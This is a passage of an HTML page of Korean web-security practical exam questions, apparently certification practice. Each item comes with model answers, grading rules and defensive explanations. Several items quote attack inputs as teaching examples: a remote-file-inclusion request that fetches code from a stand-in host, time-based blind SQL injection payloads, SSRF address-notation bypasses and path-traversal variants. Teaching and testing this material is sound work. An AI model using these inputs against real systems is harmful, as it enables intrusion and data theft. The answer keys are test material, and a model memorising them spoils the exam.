+  </details>
+</section>
+
+<section class="q" id="q17">
+  <div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">파일 삽입</span><span class="tag">난이도 하</span></div>
+  <p class="q-body"><code>include($_GET['page'])</code>를 쓰는 PHP 페이지에서 <code>page=http://evil.example.net/t.txt</code> 요청으로 외부 파일 속 코드가 실행되었다. 이 공격이 성립했다면 기본값(Off)과 달리 php.ini에서 켜져(On) 있었다고 볼 수 있는 지시자의 이름을 쓰시오.</p>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> allow_url_include</p>
+    <p>채점 기준: 정확한 이름이면 3점. <code>allow_url_include</code>와 <code>allow_url_fopen</code>을 함께 쓰면 3점. <code>allow_url_fopen</code>만 쓰면 1점(원격 URL 열기 일반을 정하는 지시자[Directive]로 기본값이 On이며, include 계열의 원격 포함은 <code>allow_url_include</code>가 정한다).</p>
+    <p>해설: 외부 URL의 파일을 포함시키는 것은 RFI(Remote File Inclusion)다. <code>allow_url_include</code>의 기본값은 Off이므로, RFI가 되었다면 이 값이 켜져 있다는 뜻이다. 이 지시자는 <code>allow_url_fopen</code>도 켜져 있어야 동작하므로 RFI의 전제는 엄밀히 말해 두 지시자가 모두 On인 것이다. 서버 안의 파일을 포함시키는 LFI(Local File Inclusion)는 이 설정과 무관하게 성립한다.</p>
+  </details>
+</section>
+
+<section class="q" id="q18">
+  <div class="q-head"><span class="q-no">18</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">세션 ID 판독</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">진단자가 세 계정으로 잇달아 로그인하며 받은 세션 쿠키 값과, 그 값을 Base64로 디코딩한 결과다. 물음에 답하시오.</p>
+  <div class="q-box">
+  <table>
+  <thead><tr><th>계정</th><th>로그인 시각(2026-12-09)</th><th>Set-Cookie의 SESS 값</th><th>디코딩 결과</th></tr></thead>
+  <tbody>
+  <tr><td>choi</td><td>09:20:11</td><td><code>Y2hvaXwyMDI2MTIwOTA5MjAxMQ==</code></td><td><code>choi|20261209092011</code></td></tr>
+  <tr><td>han</td><td>09:20:47</td><td><code>aGFufDIwMjYxMjA5MDkyMDQ3</code></td><td><code>han|20261209092047</code></td></tr>
+  <tr><td>oh</td><td>09:21:03</td><td><code>b2h8MjAyNjEyMDkwOTIxMDM=</code></td><td><code>oh|20261209092103</code></td></tr>
+  </tbody>
+  </table>
+  <p>㉠ 사용자 jung이 같은 날 09:31:05에 로그인했다면 받을 SESS 값을 디코딩한 모양으로 쓰시오.</p>
+  <p>㉡ 이 취약점의 이름을 쓰시오.</p>
+  <p>㉢ 세션 ID를 만들 때 써야 할 난수 생성기의 종류를 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ <code>jung|20261209093105</code> ㉡ 세션 예측(예측 가능한 세션 ID) ㉢ CSPRNG(Cryptographically Secure PRNG, 앞선 출력으로 다음 값을 추측할 수 없게 만든 의사난수 생성기)</p>
+    <p>인정 답안: ㉡ 불충분한 세션 관리(2026판 기반시설 가이드 항목명), Session Prediction ㉢ Cryptographically Secure PRNG, 보안 난수 생성기. ㉢에 "난수"만 쓰면 0.5점(일반 의사난수는 앞선 출력으로 다음 값을 추측할 수 있다).</p>
+    <p>채점 기준: 각 1점, 총 3점. ㉠은 구분자 <code>|</code>와 14자리 시각까지 맞아야 1점이다. ㉡에 "세션 고정(Session Fixation)"은 0점(로그인 전후 ID 재사용의 문제다).</p>
+    <p>해설: 값이 길고 무작위처럼 보여도 Base64는 암호화(Encryption)가 아니라 인코딩이므로 누구나 푼다. 풀어 보면 "아이디|로그인 시각(연월일시분초)"이라는 규칙이 있으므로, 공격자는 대상의 아이디와 대략의 로그인 시각만 알면 초 단위로 값을 바꿔 가며 남의 세션 ID를 만들어 보낼 수 있다. 세션 ID의 안전성은 길이가 아니라 추측해야 할 불확실성의 양, 곧 엔트로피(Entropy)로 판단한다. 대책은 세션 ID를 CSPRNG 난수로 만들고(직접 만들지 말고 개발 언어나 WAS[Web Application Server]가 제공하는 세션 관리 기능을 쓴다), 사용자 정보는 ID에 담지 않고 서버 세션에 저장하는 것이다(개념편 11절, 그림 K11-17).</p>
+  </details>
+</section>
+
+<section class="q" id="q19">
+  <div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">세션</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">진단 결과 로그인 전에 발급된 세션 ID가 로그인 성공 뒤에도 그대로 쓰였다. 이 상태를 이용하는 공격의 이름(㉠)과, 개발자가 로그인 처리 코드에 넣어야 할 조치(㉡)를 한 줄로 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 세션 고정(Session Fixation) ㉡ 인증 성공 시 기존 세션을 무효화하고 새 세션 ID를 발급한다</p>
+    <p>인정 답안: ㉠ Session Fixation ㉡ "로그인 시 세션 ID 재발급", <code>session.invalidate()</code> 후 새 세션 생성, <code>session_regenerate_id(true)</code>, <code>changeSessionId()</code>.</p>
+    <p>채점 기준: 각 1.5점. ㉡에 "세션 타임아웃 단축", "HttpOnly 설정"을 쓰면 0점.</p>
+    <p>해설: 세션 고정(Session Fixation)은 공격자가 미리 알고 있는 세션 ID를 피해자가 로그인에 쓰게 만드는 공격이다. ID를 훔칠 필요가 없으므로 HttpOnly·Secure로는 막지 못하고, 로그인 시점의 재발급만이 직접 대책이다(개념편 11절, 그림 K11-18).</p>
+  </details>
+</section>
+
+<section class="q" id="q20">
+  <div class="q-head"><span class="q-no">20</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">설정 진단</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">다음은 진단 대상의 web.xml 설정이다. ㉠ 20의 단위를 쓰고, ㉡ 세션 ID가 Referer 헤더·접근 로그로 새지 않도록 <code>tracking-mode</code>에 넣어야 할 값을 쓰시오.</p>
+  <pre><code>&lt;session-config&gt;
+  &lt;session-timeout&gt;20&lt;/session-timeout&gt;
+  &lt;tracking-mode&gt;URL&lt;/tracking-mode&gt;
+&lt;/session-config&gt;</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 분(마지막 요청 이후 20분 동안 요청이 없으면 만료) ㉡ COOKIE</p>
+    <p>채점 기준: ㉠ 1.5점(단위만 맞아도 1.5점), ㉡ 1.5점(대소문자는 따지지 않는다. "쿠키로만 전달"처럼 뜻만 쓰면 0.5점).</p>
+    <p>해설: 현재 값 <code>URL</code>은 URL 재작성, 곧 주소에 <code>;jsessionid=…</code>를 붙여 세션 ID를 전달하게 한다. URL에 실린 세션 ID는 Referer 헤더, 접근 로그, 북마크로 새고 세션 고정에 쓰이므로 <code>COOKIE</code>로 바꿔 쿠키로만 전달하게 한다(개념편 11절).</p>
+  </details>
+</section>
+
+<section class="q" id="q21">
+  <div class="q-head"><span class="q-no">21</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">응답 시간 분석</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">공지 상세 페이지(DBMS는 MySQL)에 보낸 요청과 응답 시간이다(값은 URL 디코딩한 모양). 2행과 3행의 화면은 똑같이 "글이 없습니다"였다. 물음에 답하시오(ASCII 코드에서 소문자 a는 97이다).</p>
+  <pre><code>1  /notice/view?no=31                                                           0.08초
+2  /notice/view?no=31 AND IF(ASCII(SUBSTRING(DATABASE(),1,1))&gt;109,SLEEP(3),0)   3.09초
+3  /notice/view?no=31 AND IF(ASCII(SUBSTRING(DATABASE(),1,1))&gt;110,SLEEP(3),0)   0.07초</code></pre>
+  <div class="q-box">
+  <p>㉠ 이 결과로 판정하는 SQL 인젝션 기법의 이름을 쓰시오.</p>
+  <p>㉡ 2·3행으로 알아낸 현재 DB 이름의 첫 글자를 쓰시오.</p>
+  <p>㉢ 이 취약점의 KISA 소프트웨어 보안약점 항목명을 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 시간 기반 블라인드 SQL 인젝션 ㉡ n ㉢ SQL 삽입</p>
+    <p>인정 답안: ㉠ Time-based Blind SQL Injection, 시간 지연 기반 SQL 인젝션 ㉡ "코드값 110인 n". ㉠에 "블라인드 SQL 인젝션"만 쓰면 0.5점, "불리언 기반"은 0점(화면이 같아 참·거짓이 화면으로 갈리지 않았다). ㉢에 "SQL 인젝션"은 0점(항목명을 물었다).</p>
+    <p>채점 기준: 각 1점, 총 3점.</p>
+    <p>해설: 2·3행의 화면이 같으므로 화면 차이로는 판정할 수 없고, 근거는 응답 시간뿐이다. <code>SUBSTRING(DATABASE(),1,1)</code>이 DB 이름의 첫 글자를 잘라 내고 <code>ASCII</code>가 그 코드값을 돌려준다. 2행 "<code>&gt;109</code>"가 참이라 <code>SLEEP(3)</code>이 실행되어 3초 늦었고, 3행 "<code>&gt;110</code>"은 거짓이라 바로 끝났다. 109보다 크고 110보다 크지 않으므로 코드값은 110이고, a=97에서 13 뒤인 n이다. 이 질문을 글자마다 반복하면 오류 문구 없이도 DB 이름 전체를 알아낸다(개념편 2절, 그림 K11-4와 그 아래 설명). 항목명은 문서마다 다르다. KISA 소프트웨어 보안약점은 "SQL 삽입", 2026판 기반시설 가이드는 "SQL 인젝션"이다(개념편 13절 표).</p>
+  </details>
+</section>
+
+<section class="q" id="q22">
+  <div class="q-head"><span class="q-no">22</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">요청 비교</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">회원 kim으로 로그인한 진단자가 자기 영수증 화면을 연 뒤, 웹 프록시에서 영수증 번호만 1 줄여 다시 보냈다. 이 취약점의 이름(㉠)과, 서버 코드에서 해야 할 조치(㉡)를 한 줄로 쓰시오.</p>
+  <pre><code>GET /mypage/receipt.do?receiptId=88412   (kim의 세션 쿠키)  →  200, kim의 결제 영수증
+GET /mypage/receipt.do?receiptId=88411   (kim의 세션 쿠키)  →  200, park의 결제 영수증(이름·배송지·카드 끝 네 자리)</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 안전하지 않은 직접 객체 참조(IDOR, Insecure Direct Object Reference) ㉡ 영수증을 조회할 때 세션의 로그인 사용자 ID를 소유자 조건으로 함께 걸어(예: <code>WHERE receipt_id = ? AND member_id = ?</code>) 남의 영수증이면 403 또는 404로 거부한다</p>
+    <p>인정 답안: ㉠ Insecure Direct Object Reference, 파라미터 변조(Parameter Tampering), 불충분한 권한 검증(2026판 기반시설 가이드 항목명), 부적절한 인가(KISA 보안약점 항목명) ㉡ "요청마다 서버에서 자원 소유자 확인", "서버 측 인가 검사".</p>
+    <p>채점 기준: 각 1.5점. ㉠에 "불충분한 인증", "세션 하이재킹(Session Hijacking)"은 0점(kim의 로그인은 정상이다). ㉡에 "번호를 난수로 바꾼다"만 쓰면 0.5점(추측을 어렵게 할 뿐 확인이 아니다), "로그인 여부 확인"은 0점(이미 하고 있다).</p>
+    <p>해설: 두 요청 모두 kim의 정상 세션으로 보냈으므로 인증(Authentication)은 문제가 없다. 서버가 "이 영수증이 요청한 사용자의 것인가"를 묻지 않은 인가(Authorization)의 문제다. 번호가 연속이면 공격자는 숫자를 바꿔 가며 모든 회원의 영수증을 내려받을 수 있다. 개념편 10절 그림 K11-16의 (나)가 같은 진단이다.</p>
+  </details>
+</section>
+
+<section class="q" id="q23">
+  <div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">응답 판독</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">다음은 회원 가입 페이지의 응답 일부다. 이 응답에서 드러난 취약점의 이름(㉠)을 2026판 기반시설 가이드의 항목명으로 쓰고, 2행의 헤더를 없애려면 php.ini에서 Off로 바꿔야 할 지시자(㉡)를 쓰시오.</p>
+  <pre><code>1  HTTP/1.1 200 OK
+2  X-Powered-By: PHP/7.4.3
+3  Content-Type: text/html; charset=UTF-8
+4
+5  &lt;!-- 개발용: 테스트 계정 qa_admin / Qa!2026dev, API 서버 10.20.3.15:8443 --&gt;
+6  &lt;form action="/member/join.php" method="post"&gt; …</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 정보 누출(Information Leakage) ㉡ expose_php</p>
+    <p>인정 답안: ㉠ 정보 노출 ㉡ <code>expose_php = Off</code>.</p>
+    <p>채점 기준: 각 1.5점. ㉠에 "에러 페이지 적용 미흡"은 0점(이 응답은 오류 화면이 아니다). ㉡에 <code>display_errors</code>는 0점(화면의 오류 출력을 정하는 지시자다).</p>
+    <p>해설: 2행은 PHP를 쓰며 그 정확한 버전이 무엇인지 알려 주어, 그 버전의 알려진 취약점(Vulnerability)을 고르는 출발점이 된다. 5행의 HTML 주석은 브라우저 화면에 보이지 않을 뿐 소스 보기나 프록시(Proxy)로 누구나 읽으며, 테스트 계정과 내부 서버 주소를 그대로 넘겨준다. 둘 다 서비스에는 필요 없는데 응답에 실린 내부 정보다. 조치는 <code>expose_php = Off</code>와, 운영 배포 전에 주석 속 계정·내부 IP를 지우는 것이다. 이미 노출된 테스트 계정은 삭제하거나 비밀번호를 바꾼다. <code>Server</code> 헤더 같은 웹 서버 설정은 K12에서 다룬다(개념편 12절, 그림 K11-19).</p>
+  </details>
+</section>
+
+<section class="q" id="q24">
+  <div class="q-head"><span class="q-no">24</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">절차 진단</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">휴대폰 번호 변경 기능은 ① <code>/my/phone/step1.do</code>(문자 인증번호 확인) → ② <code>/my/phone/step2.do</code>(새 번호 입력) → ③ <code>/my/phone/step3.do</code>(저장)의 순서로 진행된다. 진단자가 로그인만 한 상태에서 ①·②를 거치지 않고 아래 요청을 바로 보내자 번호가 바뀌었다. 2026판 기반시설 가이드의 점검 항목명(㉠)과 서버 쪽 대책(㉡)을 한 줄로 쓰시오.</p>
+  <pre><code>POST /my/phone/step3.do HTTP/1.1
+Host: www.example.co.kr
+Cookie: SESSIONID=0c5e19a7d3b84f62a1e9077b4d2c8f35
+Content-Type: application/x-www-form-urlencoded
+
+newPhone=010-5555-0142</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 프로세스 검증 누락 ㉡ 서버가 본인 인증 단계의 완료 상태를 세션에 기록하고, 저장 단계에서 그 상태를 확인해 없으면 거부한다(처리 후에는 상태를 지운다)</p>
+    <p>인정 답안: ㉡ "단계마다 앞 단계 완료 여부를 서버 세션으로 확인". ㉠에 "강제 브라우징(Forced Browsing)"은 0.5점(URL을 직접 부르는 공격 방식의 이름이고, 점검 항목명을 물었다). "불충분한 인증 절차"는 0.5점(중요 기능에 재인증 단계가 아예 없는 경우를 보는 항목이다. 여기서는 단계가 있는데 건너뛸 수 있다).</p>
+    <p>채점 기준: 각 1.5점. ㉡에 "자바스크립트로 단계 순서 확인", "Referer 헤더 확인"은 0점(둘 다 클라이언트가 정하거나 건너뛸 수 있다), "숨은 필드에 인증 완료 표시"는 0점(파라미터 변조로 바꾼다).</p>
+    <p>해설: 로그인 세션은 정상이므로 인증 자체의 문제가 아니라, 서버가 "이 사용자가 앞 단계를 정말 마쳤는가"를 확인하지 않은 문제다. 화면 흐름이 ①→②→③이어도 각 URL은 따로 요청할 수 있으므로, 순서는 서버가 세션에 남긴 상태로만 강제할 수 있다. 문자 인증을 건너뛰고 번호를 바꾸면 그 번호로 본인 확인·비밀번호 재설정을 받아 계정을 가로챌 수 있다(개념편 13절 "이 장에서 깊이 다루지 않은 점검 항목", 10절).</p>
+  </details>
+</section>
+
+<!-- ====================================================== 서술형 -->
+<h2 id="essay">서술형</h2>
+
+<section class="q" id="q25">
+  <div class="q-head"><span class="q-no">25</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">SQL 인젝션</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">Prepared Statement가 SQL 인젝션을 막는 원리를 "문자열 결합 방식"과 처리 순서를 비교해 설명하고, Prepared Statement로 바인딩할 수 없는 자리의 대책을 함께 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 문자열 결합 방식은 입력을 SQL 문자열에 먼저 이어 붙인 뒤 DB가 문장 전체를 파싱하므로, 입력 속 따옴표·연산자·주석이 SQL 문법으로 해석된다. Prepared Statement는 <code>?</code> 자리를 비운 SQL 구조를 먼저 전달해 파싱·확정하고, 입력은 나중에 그 자리에 값(데이터)으로만 바인딩한다. 구조가 확정된 뒤 들어온 값은 문법이 될 수 없으므로 입력이 질의 구조를 바꾸지 못한다. 테이블·컬럼 이름, ORDER BY 정렬 기준·방향처럼 바인딩할 수 없는 자리는 서버 코드에서 정한 허용 목록 안의 값만 쓰도록 한다.</p>
+    <p>채점 기준(12점): ① 결합 방식에서 입력이 문법으로 해석되는 이유 2.5점 ② "구조를 먼저 확정, 값은 나중에 바인딩" 4.5점 ③ 결과적으로 입력이 구조를 바꿀 수 없다는 결론 2.5점 ④ 바인딩 불가 자리 + 허용 목록 2.5점. 보완책(오류 메시지 숨김, DB 계정 최소 권한[Least Privilege])만 쓰고 ②가 없으면 ②는 0점.</p>
+    <p>해설: 판정 기준은 함수 이름이 아니라 "입력이 <code>?</code>로 들어가는가"다. <code>prepareStatement()</code>에 이미 입력이 결합된 문자열을 넘기면 여전히 취약하다(개념편 2절, 그림 K11-5).</p>
+  </details>
+</section>
+
+<section class="q" id="q26">
+  <div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">XSS·CSRF</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">XSS와 CSRF의 차이를 ① 공격의 실체(피해자 브라우저에서 무엇이 일어나는가) ② 공격자가 응답을 읽을 수 있는가, 또 읽어야 하는가 ③ 근본 대책의 세 관점으로 비교 서술하시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>① XSS는 공격자가 넣은 스크립트가 취약한 사이트의 응답에 섞여 피해자 브라우저에서 그 사이트의 권한으로 <strong>실행</strong>되는 것이다. CSRF는 피해자 브라우저가 공격자가 정한 <strong>요청을 대상 사이트로 보내고</strong>, 브라우저가 붙인 쿠키 때문에 서버가 이를 본인 요청으로 처리하는 것이다.</li>
+    <li>② XSS는 스크립트가 같은 출처에서 실행되므로 페이지 내용·쿠키(HttpOnly가 아닐 때)를 읽어 보낼 수 있다(공격 목적에 따라 읽지 않고 요청만 보낼 수도 있다). CSRF는 응답을 읽을 수 없고, 읽을 필요도 없이 요청이 처리되기만 하면 된다.</li>
+    <li>③ XSS의 근본 대책은 출력 문맥에 맞는 출력 인코딩(Output Encoding)이고, 보조 대책은 CSP(Content Security Policy)와 HttpOnly다. CSRF의 근본 대책은 예측 불가능한 CSRF 토큰 검증과 중요 기능 재인증(보조: SameSite 쿠키, Origin 검사)이다.</li>
+    </ul>
+    <p>채점 기준(12점): 관점마다 4점(XSS·CSRF 각각 2점). ③에서 HttpOnly를 CSRF 대책으로 쓰면 그 항목 0점.</p>
+    <p>해설: 같은 사이트에 XSS가 있으면 스크립트가 페이지를 읽어 CSRF 토큰을 얻을 수 있으므로, CSRF 대책은 XSS 대책 위에서만 성립한다. 크로스 사이트 스크립팅(XSS, Cross-Site Scripting)의 출력 인코딩과 CSRF 토큰은 서로를 대신하지 않는다(개념편 3·4절).</p>
+  </details>
+</section>
+
+<section class="q" id="q27">
+  <div class="q-head"><span class="q-no">27</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">파일 업로드</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">파일 업로드 취약점으로 웹셸이 실행되려면 성립해야 하는 두 가지 조건을 쓰고, 각 조건을 끊는 대책을 두 가지 이상씩 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>조건 ① 서버에서 실행 가능한 파일(jsp, php, asp 등)이 업로드된다. 대책: 서버 측 확장자 허용 목록 검증(마지막 확장자를 소문자로 바꿔 비교), 파일 내용 검사(형식 해석·재인코딩), 크기 제한, 클라이언트가 보낸 Content-Type은 신뢰하지 않음.</li>
+    <li>조건 ② 업로드된 파일을 URL로 요청하면 서버가 실행한다. 대책: 웹 루트(Document Root) 밖에 저장, 저장 파일명을 서버가 난수로 생성(원래 이름은 DB에), 업로드 디렉터리의 스크립트 실행 권한 제거, 다운로드는 권한 확인 후 스크립트를 거쳐 <code>Content-Disposition: attachment</code>로 전송.</li>
+    </ul>
+    <p>채점 기준(12점): 조건 두 개 각 2점, 조건별 대책 각 4점(대책 하나당 2점, 최대 두 개). 확장자 "차단 목록"만 쓰면 해당 대책 0.5점.</p>
+    <p>해설: 웹셸(Web Shell)은 두 조건 중 하나만 끊어도 실행되지 않는다. 확장자 검증은 대체 확장자(<code>.phtml</code>, <code>.jspx</code>), 대소문자, 이중 확장자로 뚫리기 쉬우므로 조건 ②를 끊는 저장 방식이 더 확실한 방어다. 파일 업로드 취약점(File Upload Vulnerability)의 KISA 소프트웨어 보안약점(Weakness) 항목명은 "위험한 형식 파일 업로드"다(개념편 7절, 그림 K11-12·K11-13).</p>
+  </details>
+</section>
+
+<section class="q" id="q28">
+  <div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">SSRF</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">사용자가 입력한 URL의 내용을 서버가 가져와 보여 주는 기능의 SSRF 대응 방안을 네 가지 쓰고, "127.0.0.1"·"localhost" 문자열을 막는 필터만으로 부족한 이유를 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 대응: ① 업무상 필요한 도메인·IP만 허용하는 허용 목록 ② 이름을 해석한 IP가 루프백(Loopback, 127.0.0.0/8)·사설 대역(10/8, 172.16/12, 192.168/16)·링크 로컬(169.254/16)이면 거부하고, 검사한 그 IP로 접속 ③ http·https 외의 스킴(file 등) 차단 ④ 리다이렉트 자동 추적 금지 ⑤ 웹 서버에서 내부망으로 나가는 연결을 방화벽(Firewall)으로 제한하고, 클라우드 메타데이터는 토큰을 요구하는 방식으로 전환. 부족한 이유: 같은 주소를 10진수(2130706433)·16진수(0x7f000001)·축약(127.1) 등 다른 표기로 쓰거나, 내부 IP로 해석되는 도메인, 외부 URL에서 내부 주소로의 리다이렉트를 쓰면 문자열 비교를 우회하므로, 판단은 문자열이 아니라 최종 해석된 IP로 해야 한다.</p>
+    <p>채점 기준(12점): 대응 방안 하나당 1.75점(최대 네 개, 7점), 부족한 이유 5점(우회 표기 2.5점, "해석된 IP로 판단" 2.5점).</p>
+    <p>해설: 검사할 때와 접속할 때 도메인 이름을 DNS(Domain Name System)로 따로 해석하면 그 사이에 결과가 바뀌는 DNS 재바인딩(DNS Rebinding)에 당하므로, 검사한 IP 자체로 접속한다(개념편 5절 심화).</p>
+  </details>
+</section>
+
+<section class="q" id="q29">
+  <div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">경로 조작</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">파일 다운로드 기능의 경로 조작 대책으로 "정규화 후 검증"을 하라고 한다. 그 의미를 설명하고, 다음 검사 코드가 가진 문제점을 쓰시오.</p>
+  <pre><code>String path = "/var/www/app/files/" + request.getParameter("file");
+if (!path.contains("../")) { send(new File(path)); }</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 정규화 후 검증이란 입력을 실제로 사용할 마지막 형태, 곧 URL 디코딩을 마치고 <code>..</code>·심볼릭 링크(Symbolic Link)를 모두 풀어 얻은 실제 절대 경로로 바꾼 다음, 그 경로가 허용된 기준 디렉터리 안에 있는지를 검사하는 것이다. 제시된 코드는 정규화 전 문자열에서 <code>../</code>만 찾으므로 ① 윈도우 서버에서의 구분자 <code>..\</code> ② 기준 디렉터리 안에 심어 둔 심볼릭 링크 ③ (<code>send()</code>나 그 아래 계층이 값을 한 번 더 디코딩·변환한다면) 검사를 통과한 뒤에야 <code>../</code>가 되는 인코딩 표기 등을 막지 못하고, 기준 디렉터리 밖인지 여부를 전혀 확인하지 않는다. 바른 방식은 <code>Paths.get(base).resolve(file).toRealPath()</code>처럼 실제 경로를 구한 뒤 <code>startsWith(base)</code>로 경로 단위 비교를 하거나, 파일을 식별 번호로 지정해 경로를 서버가 정하는 것이다.</p>
+    <p>채점 기준(12점): 정규화 후 검증의 의미 5점(마지막 형태로 변환 2.5, 기준 디렉터리 안인지 검사 2.5), 코드의 문제점 4.5점(우회 예 하나당 1점, 최대 2점 + 범위 검사 부재 2.5점), 바른 방식 2.5점.</p>
+    <p>해설: ③은 조건부다. <code>getParameter</code>는 이미 한 번 디코딩한 값을 돌려주고 <code>java.io.File</code>은 URL 인코딩(URL Encoding)을 풀지 않으므로, 제시된 두 줄만 보면 <code>%252e%252e%252f</code>는 <code>%2e%2e%2f</code>라는 글자 그대로의 파일 이름이 될 뿐이다. 검사 뒤에 디코딩하는 단계가 따로 있을 때만 우회가 된다. 그래서 이 코드에서 확실히 성립하는 문제점은 ①·② 같은 정규화 전 검사의 한계와 범위 검사 부재다. 문자열 접두어 비교를 쓸 때는 <code>/var/www/app/files2</code>도 통과하지 않도록 끝에 구분자를 붙인다. 자바의 <code>Path.startsWith</code>는 디렉터리 이름 단위로 비교하므로 이 함정이 없다(개념편 8절 심화).</p>
+  </details>
+</section>
+
+<section class="q" id="q30">
+  <div class="q-head"><span class="q-no">30</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">세션</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">웹 애플리케이션의 세션 관리를 점검할 때 확인할 항목을 세션 ID의 생성·전달·갱신·만료 네 단계로 나누어 단계별로 한 가지 이상 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>생성: 세션 ID가 CSPRNG(Cryptographically Secure PRNG, 앞선 출력으로 다음 값을 추측할 수 없게 만든 의사난수 생성기)로 만든 난수여서 순번·시각·사용자 정보 같은 규칙이 없고 추측이 불가능한가(세션 예측).</li>
+    <li>전달: 쿠키로만 전달하고 URL에 싣지 않는가, 쿠키에 Secure·HttpOnly·SameSite 속성이 있는가, 전 구간 HTTPS인가.</li>
+    <li>갱신: 로그인 성공·권한 변경 시 기존 세션을 무효화하고 새 ID를 발급하는가(세션 고정).</li>
+    <li>만료: 일정 시간 요청이 없으면 끝나는 유휴 만료와 절대 만료 시간이 있는가, 로그아웃 시 서버 쪽 세션을 폐기해 옛 ID로 재접근이 안 되는가(불충분한 세션 만료).</li>
+    </ul>
+    <p>채점 기준(12점): 단계당 3점. 단계와 항목이 어긋나면(예: "HttpOnly"를 갱신에 씀) 그 단계 0점.</p>
+    <p>해설: 세션 ID는 사실상 로그인이 끝난 비밀번호다. 안전성은 길이가 아니라 엔트로피(Entropy)로 판단하며, 긴 값이라도 "아이디+시각"을 인코딩한 것이면 예측된다(개념편 11절, 그림 K11-17).</p>
+  </details>
+</section>
+
+<section class="q" id="q31">
+  <div class="q-head"><span class="q-no">31</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">정보 누출</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">작은따옴표 하나를 넣은 요청에 DBMS 오류 문구와 스택 트레이스, WAS 버전이 화면에 출력되었다. 이것이 위험한 이유를 두 가지 쓰고, Java 웹 애플리케이션(web.xml)과 PHP(php.ini)에서의 조치 설정을 각각 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
